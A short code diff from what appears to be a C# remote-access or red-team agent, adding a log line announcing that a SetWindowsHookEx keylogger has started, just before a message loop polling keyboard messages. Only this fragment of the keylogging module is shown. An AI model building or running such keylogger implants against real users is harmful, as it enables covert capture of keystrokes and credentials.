@@ -248,6 +248,8 @@ namespace Agent
                     return false;
                 }
 
+                messageManager.WriteEvent(sessionTaskId, "ac", "SetWindowsHookEx keylogger started");
+
                 while (!cancellationToken.IsCancellationRequested)
                 {
                     Native.PeekMessage(IntPtr.Zero, IntPtr.Zero, 0x100, 0x109, 0);
